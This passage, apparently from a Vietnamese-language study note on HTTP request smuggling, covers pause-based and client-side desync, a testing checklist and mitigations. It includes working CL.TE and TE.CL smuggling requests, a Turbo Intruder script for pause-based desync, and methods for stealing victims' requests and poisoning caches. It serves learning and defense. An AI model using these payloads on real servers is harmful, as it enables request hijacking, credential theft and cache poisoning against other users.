+Lợi dụng Read timeout của Server (phát hiện trên Apache HTTP Server bản cũ trước 2.4.53). Thường các Server dễ dính lỗ hổng Pause-based hơn nếu chúng tự tạo ra Response (như Server-level redirect) thay vì đẩy Request đó xuống cho ứng dụng xử lý.
+
+Điều kiện: Front-end chuyển từng byte, không timeout trước Back-end, và Back-end giữ kết nối sau timeout.
+
+```http
+POST /example HTTP/1.1
+Host: vulnerable-website.com
+Connection: keep-alive
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 34
+
+GET /hopefully404 HTTP/1.1
+Foo: x
+```
+
+Sử dụng Turbo Intruder:
+
+```python
+def queueRequests(target, wordlists):
+    engine = RequestEngine(endpoint=target.endpoint,
+                           concurrentConnections=1,
+                           requestsPerConnection=100,
+                           pipeline=False)
+
+    engine.queue(target.req, pauseMarker=['\r\n\r\n'], pauseTime=60000)
+    # Hoặc dùng tham số Offset: pauseBefore=-34
+
+    followUp = 'GET / HTTP/1.1\r\nHost: vulnerable-website.com\r\n\r\n'
+    engine.queue(followUp)
+
+def handleResponse(req, interesting):
+    table.add(req)
+```
+
+Đối với Client-side CSD, dùng đòn tấn công Active MITM trì hoãn các gói TCP cuối cùng từ trình duyệt đến máy chủ. Người tấn công đệm Request đầu tiên để hệ điều hành cắt nó thành nhiều gói TCP, và tạo kích thước đặc trưng cho gói cuối cùng để biết đường giữ nó lại, ép Server Timeout.
+
+## 5. Checklist Kiểm thử và Nhận diện
+
+| Phương pháp kiểm thử | Mô tả |
+|---|---|
+| Kiểm thử Timing CL.TE | Gửi Request có Content-Length ngắn hơn độ dài thực tế của Chunked body và chờ Time delay |
+| Kiểm thử Timing TE.CL | Gửi Request có Transfer-Encoding: chunked và Content-Length rất nhỏ trỏ đến Chunk 0 bị cắt cụt |
+| Xác nhận Phản hồi khác biệt | Gửi Attack request để lại phần thừa trên socket, ngay sau đó gửi Normal request kiểm tra xem nó có bị lỗi (như 404) hay không |
+| Rò rỉ Internal Headers | Smuggle một Request POST với Content-Length lớn để Front-end nối Request của nạn nhân vào Body và phản chiếu trên giao diện |
+| Đánh cắp Request người dùng | Sử dụng comment/post endpoint để ép Request của nạn nhân tự ghép nối vào tham số lưu trữ |
+| Cache Poisoning | Gửi Request Desync có chứa Host Header độc hại để ép Cache lưu trữ trang chuyển hướng của Hacker cho tài nguyên tĩnh |
+| Client-Side Desync (CSD) | Sử dụng browser-fetch no-cors POST trỏ đến endpoint đích có chứa Header Content-Length sai lệch để gây Desync socket của trình duyệt |
+| Pause-Based Desync | Gửi một phần Request và tạm dừng (Read Timeout) để ép Back-end xử lý phần byte đó thành Request độc lập |
+
+
+
+Kiểm thử bằng Kỹ thuật tính thời gian: Gửi Request gây Time delay. Nhớ test CL.TE trước để tránh làm gián đoạn hệ thống.
+
+CL.TE:
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Transfer-Encoding: chunked
+Content-Length: 4
+
+1
+A
+X
+```
+*Lưu ý về byte (CRLF): 4 byte đầu tiên của Body là `1`, `\r`, `\n`, `A`. Front-end (CL) sẽ chỉ gửi đúng 4 byte này `1\r\nA`. Back-end (TE) đọc kích thước chunk là 1, đã đọc đủ 1 byte `A`, và treo chờ đợi chuỗi kết thúc chunk `\r\n` (CRLF) vốn đã bị Front-end cắt mất. Việc chờ đợi này tạo ra Time delay.*
+
+TE.CL:
+
+```http
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Transfer-Encoding: chunked
+Content-Length: 6
+
+0
+
+X
+```
+*Lưu ý về byte: Front-end (TE) đọc xong chunk 0 là `0\r\n\r\n` (tổng 5 byte) thì dừng và gửi đi. Back-end (CL) đọc Content-Length là 6 byte, nên nó bị thiếu 1 byte so với 5 byte thực tế nhận được, dẫn đến treo chờ (Time delay).*
+
+Xác nhận bằng Phản hồi khác biệt: Gửi Attack request, tiếp nối bằng Normal request để kiểm tra xem Normal request có bị sửa đổi hay không.
+
+Xác nhận TE.CL:
+
+```http
+POST /search HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+
+7c
+POST /404 HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 144
+
+x=
+0
+```
+*Lưu ý về byte: Kích thước chunk `7c` trong hệ Hex tương đương 124 byte. Tổng số lượng byte từ `POST /404...` cho đến hết `x=` bắt buộc phải là 124 byte thì Front-end mới parse thành công (dấu xuống dòng ẩn `\r\n` liền sau `x=` chính là chuỗi kết thúc chunk).*
+
+Normal request bị đẩy thành:
+
+```http
+POST /404 HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 144
+
+x=
+0
+
+POST /search HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 11
+
+q=smuggling
+```
+
+Lưu ý sống còn:
+- Gửi 2 Request qua 2 kết nối mạng khác nhau.
+- Dùng chung URL và Parameters để lách qua Load Balancer.
+- Gửi Normal request ngay lập tức để thắng Race condition.
+- Có thể phải gửi lại nhiều lần nếu Load Balancer định tuyến sai máy chủ.
+- Cẩn thận rủi ro tổn thất ngoài ý muốn làm hỏng Request của người dùng khác.
+
+Quy trình 6 bước Test CSD:
+- Thăm dò Vector: Thử gửi `Content-Length` dài hơn Body.
+- Xác nhận Vector: Bằng cách ép lỗi %2e%2e%2f hoặc Referer.
+- Xây dựng PoC Browser.
+- Tìm Gadget.
+- Tạo Exploit trong Burp.
+- Chạy Exploit trong Browser.
+## 6. Cách phòng ngừa và Khắc phục
+
+Sử dụng `HTTP/2` từ đầu đến cuối và vô hiệu hóa HTTP Downgrading nếu có thể. `HTTP/2` sinh ra với cơ chế độ dài mạnh mẽ để triệt tiêu lỗi này.
+
+Nếu bắt buộc dùng HTTP Downgrading, xác thực chặt chẽ Request theo chuẩn `HTTP/1`.1 (Từ chối Request có khoảng trắng ở Method, dấu hai chấm trong tên Header, hoặc Newline trong Header).
+
+Đảm bảo Front-end server chuẩn hóa các Request mập mờ, và Back-end phải từ chối mọi Request mập mờ, đóng luôn kết nối TCP.
+
+Không bao giờ mặc định rằng các Request sẽ không chứa Body. Đây là nguyên nhân cốt lõi gây ra CL.0 và Client-side Desync.
+
+Thiết lập mặc định: Hủy bỏ kết nối nếu có bất kỳ lỗi cấp máy chủ nào xảy ra khi xử lý Request.
+
+Nếu lưu lượng đi qua Forward proxy, hãy bật Upstream `HTTP/2`.
+
+Lưu ý: Việc vô hiệu hóa tái sử dụng kết nối ở Back-end giúp giảm thiểu một số kiểu tấn công, nhưng không thể chống lại Request Tunnelling.
+
+## Tham khảo
+
+- [PortSwigger — HTTP Request Smuggling](https://portswigger.net/web-security/request-smuggling)
+- [PortSwigger — Advanced Request Smuggling](https://portswigger.net/web-security/request-smuggling/advanced)
+- [OWASP — HTTP Request Smuggling](https://owasp.org/www-community/attacks/HTTP_Request_Smuggling)
